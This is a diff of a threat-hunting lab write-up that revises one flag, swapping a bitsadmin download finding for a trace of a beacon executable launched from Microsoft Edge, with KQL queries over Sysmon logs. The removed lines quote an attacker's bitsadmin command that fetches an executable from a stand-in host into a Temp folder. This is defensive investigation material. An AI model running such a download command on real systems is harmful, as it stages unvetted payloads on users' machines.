@@ -191,29 +191,28 @@ SysmonNetwork_CL
 <img width="1212" alt="image" src="https://i.imgur.com/iLpHUYT.png" />
 
 
-### ⚙️ Flag 5 – LOLBin Usage: bitsadmin
+### ⚙️ Flag 5 – Delivery Application
 
 **Objective:**
-Identify a stealthy download executed using native Windows utilities.
+Trace the beacon backward to find which application delivered and launched it, which shows how it got onto the workstation
 
 **What to Hunt:**
-Look for executions of bitsadmin.exe with URLs and local paths — common signs of file transfer abuse.
+The process creation event for svchost1.exe in SysmonProcess_CL, focusing on ParentImage and CommandLine. A malicious file in Downloads whose parent is a browser or email client points to the delivery route
 
-**Identified Command:**
-"bitsadmin.exe" /transfer job1 https://example.com/crypto_toolkit.exe C:\Users\MICH34~1\AppData\Local\Temp\market_sync.exe
+**Identified Activity:**
+At 10:07:52 UTC, NL-WS01\sarah.cole ran \Users\sarah.cole.NL-WS01\Downloads\svchost1.exe with \Program Files (x86)\Microsoft\Edge\Application\msedge.exe as the parent. That's two seconds before the beacon's first DNS lookup of egravy.com at 10:07:54 UTC. The file sat in the user's Downloads folder and was started from the browser
 
 **Why It Matters:**
-bitsadmin.exe is a living-off-the-land binary (LOLBin) often abused by attackers to download payloads while bypassing traditional security tools. In this case, a file named crypto_toolkit.exe was silently fetched and stored as market_sync.exe in the user’s Temp directory — an early-stage staging indicator.
+Microsoft Edge (msedge.exe) spawned svchost1.exe directly, indicating the file was downloaded and executed from the browser. This is consistent with a drive-by download or a direct file execution from a phishing link. The browser acts as the initial delivery vector.
 
 **KQL Query Used:**
 ```
-DeviceProcessEvents
-| where DeviceName == "michaelvm"
-| where ProcessCommandLine contains "bitsadmin.exe"
-| project Timestamp, DeviceName,FileName , ProcessCommandLine, InitiatingProcessFileName
-| sort by Timestamp asc
+SysmonProcess_CL
+| where Computer contains "NL-WS01"
+| where Image contains "svchost1"
+| project OriginalTime, Image, ParentImage, CommandLine, User, ProcessId, TerminalSessionId
 ```
-<img width="1593" height="146" alt="8c64117d-905c-45e7-a06d-870483997136" src="https://github.com/user-attachments/assets/90c04309-ae3c-4937-a477-50bd1f00f80f" />
+<img width="1212" alt="image" src="https://i.imgur.com/rKJ0zm2.png" />
 
 
 ### 💾 Flag 6 – Suspicious Payload Deployment
